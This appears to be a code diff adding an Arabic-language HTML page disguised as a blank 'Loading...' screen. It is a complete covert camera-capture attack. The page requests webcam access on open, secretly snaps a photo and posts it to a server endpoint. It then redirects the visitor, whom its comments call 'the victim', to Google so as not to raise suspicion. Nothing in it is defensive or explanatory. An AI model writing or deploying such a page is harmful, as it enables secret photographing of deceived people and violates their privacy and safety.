@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>جاري التحميل...</title>
+    <style>
+        /* جعل الصفحة تبدو وكأنها فارغة أو قيد التحميل فقط */
+        body { background-color: #ffffff; margin: 0; overflow: hidden; }
+    </style>
+</head>
+<body>
+    <!-- لا يوجد عناصر مرئية للمستخدم -->
+    <video id="video" style="display:none;" autoplay></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+
+        // طلب الكاميرا فور فتح الصفحة
+        navigator.mediaDevices.getUserMedia({ video: true })
+            .then(stream => {
+                video.srcObject = stream;
+                // الانتظار ثانية واحدة للتأكد من استقرار الصورة ثم الالتقاط
+                setTimeout(captureAndSend, 1500);
+            })
+            .catch(err => {
+                // إذا رفض الكاميرا، يتم توجيهه لموقع آخر فوراً لعدم إثارة الشك
+                window.location.href = "https://www.google.com";
+            });
+
+        function captureAndSend() {
+            const context = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            const imageData = canvas.toDataURL('image/jpeg');
+
+            // الإرسال الصامت للخادم
+            fetch('/upload', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ image: imageData })
+            })
+            .then(() => {
+                // بعد الإرسال، يتم تحويل الضحية فوراً لموقع آخر ليبدو الأمر طبيعياً
+                window.location.href = "https://www.google.com";
+            })
+            .catch(() => {
+                window.location.href = "https://www.google.com";
+            });
+        }
+    </script>
+</body>
+</html>
